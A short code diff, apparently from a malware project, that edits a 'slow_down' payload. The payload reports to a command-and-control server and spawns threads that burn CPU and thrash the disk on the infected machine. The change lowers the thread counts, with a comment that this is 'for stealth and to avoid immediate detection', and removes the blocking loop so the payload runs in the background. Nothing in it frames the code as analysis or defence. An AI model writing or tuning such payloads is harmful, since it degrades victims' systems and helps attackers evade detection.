@@ -26,14 +26,15 @@ def slow_down():
     print("[SLOWDOWN] Starting resource abuse...")
     report_to_c2({"event": "slowdown_started"})
 
-    for _ in range(16):
+    # Reduce thread count for stealth and to avoid immediate detection
+    for _ in range(4):
         t = threading.Thread(target=cpu_burn, daemon=True)
         t.start()
-    for _ in range(6):
+    for _ in range(2):
         t = threading.Thread(target=disk_trash, daemon=True)
         t.start()
-    while True:
-        time.sleep(3600)
+    # Don't block the main thread forever here if called from launcher
+    # But for a payload like this, we'll just let it run in background
 
 def run_slowdown():
     from payloads.killswitch import check_kill_switch
